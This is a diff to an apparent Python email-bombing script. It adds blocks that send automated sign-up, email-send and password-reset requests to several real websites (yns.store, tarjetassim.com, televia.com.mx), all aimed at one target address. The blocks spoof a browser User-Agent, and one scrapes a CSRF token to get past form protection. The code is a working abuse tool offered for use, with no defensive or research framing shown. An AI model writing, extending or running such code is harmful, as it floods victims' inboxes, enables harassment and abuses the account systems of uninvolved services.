@@ -1360,3 +1360,125 @@ try:
 except Exception as e:
     print("MISENVIOS RECOVERY ERROR:", e)
     
+# =====================================
+# YNS REGISTER
+# =====================================
+
+yns_register_url = "https://yns.store/api/auth/sign-up/email"
+
+yns_register_headers = {
+    "Content-Type": "application/json",
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+    "Pragma": "no-cache",
+    "Accept": "*/*"
+}
+
+yns_register_data = {
+    "name": "bdjfjf07@gmail.com",
+    "email": USER,
+    "password": "bdjfjf07@gmail.comA",
+    "callbackURL": "/signup/redirect"
+}
+
+try:
+    r = s.post(
+        yns_register_url,
+        headers=yns_register_headers,
+        json=yns_register_data,
+        timeout=10
+    )
+
+    print("YNS REGISTER:", r.status_code)
+    print(r.text)
+
+except Exception as e:
+    print("YNS REGISTER ERROR:", e)
+
+# =====================================
+# TARJETASSIM SEND EMAIL
+# =====================================
+
+tarjetassim_url = "https://tarjetassim.com/api/auth/email"
+
+tarjetassim_headers = {
+    "Content-Type": "application/json",
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+    "Pragma": "no-cache",
+    "Accept": "*/*"
+}
+
+tarjetassim_data = {
+    "email": USER
+}
+
+try:
+    r = s.post(
+        tarjetassim_url,
+        headers=tarjetassim_headers,
+        json=tarjetassim_data,
+        timeout=10
+    )
+
+    print("TARJETASSIM SEND:", r.status_code)
+    print(r.text)
+
+except Exception as e:
+    print("TARJETASSIM SEND ERROR:", e)
+
+# =====================================
+# TELEVIA GET TOKEN & SEND MAIL
+# =====================================
+
+televia_token_url = "https://online.televia.com.mx"
+
+televia_headers = {
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+    "Pragma": "no-cache",
+    "Accept": "*/*"
+}
+
+csrf_token = ""
+
+try:
+    r = s.get(
+        televia_token_url,
+        headers=televia_headers,
+        timeout=10
+    )
+
+    print("TELEVIA GET TOKEN:", r.status_code)
+
+    match = re.search(r"ACC\.config\.CSRFToken = '(.*?)';", r.text)
+    if match:
+        csrf_token = match.group(1)
+
+except Exception as e:
+    print("TELEVIA GET TOKEN ERROR:", e)
+
+televia_mail_url = "https://online.televia.com.mx/login/pw/request"
+
+televia_mail_headers = {
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+    "Pragma": "no-cache",
+    "Accept": "*/*"
+}
+
+televia_mail_data = {
+    "email": USER,
+    "CSRFToken": csrf_token
+}
+
+try:
+    r = s.post(
+        televia_mail_url,
+        headers=televia_mail_headers,
+        data=televia_mail_data,
+        timeout=10
+    )
+
+    print("TELEVIA SEND MAIL:", r.status_code)
+    print(r.text)
+
+except Exception as e:
+    print("TELEVIA SEND MAIL ERROR:", e)
